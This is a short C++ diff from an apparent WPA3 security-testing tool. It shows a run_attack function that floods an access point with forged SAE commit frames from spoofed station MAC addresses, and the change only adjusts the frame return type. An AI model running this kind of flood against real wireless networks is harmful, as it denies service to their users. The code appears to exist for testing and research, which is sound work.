@@ -85,11 +85,11 @@ void run_attack(RunStatus &rs) {
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec")));
 	rs.process_manager.write_log_all(ATTACK_START_tag);
 	dos_helpers::timed_burst(
-		fd, sock_addr, attack_time, static_cast<size_t>(burst_size), fps_limit, [&]() -> optional<RadioTap> {
+		fd, sock_addr, attack_time, static_cast<size_t>(burst_size), fps_limit, [&]() -> optional<frame_raw_t> {
 			const auto &sta_mac = mac_pool[frame_idx % mac_pool.size()];
 			const uint16_t gid = random_dh ? available_groups[frame_idx % available_groups.size()] : available_groups.front();
 			frame_idx++;
-			return wpa3_tester::sae_helper::make_sae_commit(ap_mac, sta_mac, sae_per_group.at(gid));
+			return optional{ wpa3_tester::sae_helper::make_sae_commit(ap_mac, sta_mac, sae_per_group.at(gid)) };
 		});
 	rs.process_manager.write_log_all(ATTACK_STOP_tag);
 	interruptible_sleep(seconds(att_cfg.at("sleep_after_sec")));
